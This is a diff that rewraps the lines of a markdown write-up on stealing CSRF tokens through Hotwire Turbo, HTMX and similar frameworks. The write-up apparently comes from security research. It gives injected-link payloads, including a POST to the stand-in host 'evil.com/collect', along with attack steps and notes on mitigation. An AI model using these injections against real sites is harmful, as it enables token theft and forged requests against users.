@@ -1,16 +1,22 @@
 # HTML-Over-The-Wire Framework CSRF Token Exfiltration
 
-HOTW: server renders HTML fragments, client swaps via `fetch()`. Libraries: Hotwire Turbo (Rails 7 default), HTMX, Unpoly, Laravel Livewire, Phoenix LiveView.
+HOTW: server renders HTML fragments, client swaps via `fetch()`. Libraries:
+Hotwire Turbo (Rails 7 default), HTMX, Unpoly, Laravel Livewire, Phoenix
+LiveView.
 
-HTML injection normally low-impact → can escalate to CSRF token exfiltration via HOTW framework features. Requires only link injection (not full XSS).
+HTML injection normally low-impact → can escalate to CSRF token exfiltration via
+HOTW framework features. Requires only link injection (not full XSS).
 
-**Key concept:** HOTW propagates config through DOM. Directive on parent element cascades to all child links/forms. Injected elements within scope inherit CSRF tokens and request config.
+**Key concept:** HOTW propagates config through DOM. Directive on parent element
+cascades to all child links/forms. Injected elements within scope inherit CSRF
+tokens and request config.
 
 ---
 
 ## Variant 1: Hotwire Turbo — turbo-root Poisoning
 
-Turbo intercepts link clicks, sends same-origin links via `fetch()`, auto-attaches CSRF token from `<meta name="csrf-token">` as `X-CSRF-Token`.
+Turbo intercepts link clicks, sends same-origin links via `fetch()`,
+auto-attaches CSRF token from `<meta name="csrf-token">` as `X-CSRF-Token`.
 
 **Vulnerability:** Turbo doesn't validate turbo-root is relative or same-origin.
 
@@ -26,7 +32,8 @@ Turbo intercepts link clicks, sends same-origin links via `fetch()`, auto-attach
    <a href="https://evil.com/collect" data-turbo-method="POST">Click here</a>
    ```
 
-3. Victim click → Turbo matches against poisoned turbo-root → `fetch()` attaches `X-CSRF-Token` to cross-origin POST.
+3. Victim click → Turbo matches against poisoned turbo-root → `fetch()` attaches
+   `X-CSRF-Token` to cross-origin POST.
 4. Use stolen token against any endpoint validating via `X-CSRF-Token`.
 
 ---
@@ -43,7 +50,8 @@ Docs recommend `hx-headers` on `<body>`:
 </body>
 ```
 
-HTMX doesn't restrict inherited headers to same-origin → injected link sends inherited `X-CSRFToken` cross-origin.
+HTMX doesn't restrict inherited headers to same-origin → injected link sends
+inherited `X-CSRFToken` cross-origin.
 
 ---
 
@@ -55,7 +63,8 @@ HTMX doesn't restrict inherited headers to same-origin → injected link sends i
 | HTMX | `hx-post="..."`, `hx-put="..."`, `hx-delete="..."` | Link triggers arbitrary method |
 | Unpoly | `up-method="POST"` | Link click sends POST |
 
-`<a>` injection + CSRF token inheritance = full CSRF from low-severity HTML injection.
+`<a>` injection + CSRF token inheritance = full CSRF from low-severity HTML
+injection.
 
 ---
 
@@ -88,5 +97,7 @@ HTMX doesn't restrict inherited headers to same-origin → injected link sends i
 - Devs following official HTMX docs create vulnerable pattern by default
 - Turbo bug reported; no patch at time of writing
 - HTMX cascade by design — fix requires cross-origin restrictions
-- CSP `connect-src` limits `fetch()` destinations but doesn't prevent token attachment to allowed origins
-- HOTW frameworks make link injection far more dangerous than in traditional apps
+- CSP `connect-src` limits `fetch()` destinations but doesn't prevent token
+  attachment to allowed origins
+- HOTW frameworks make link injection far more dangerous than in traditional
+  apps
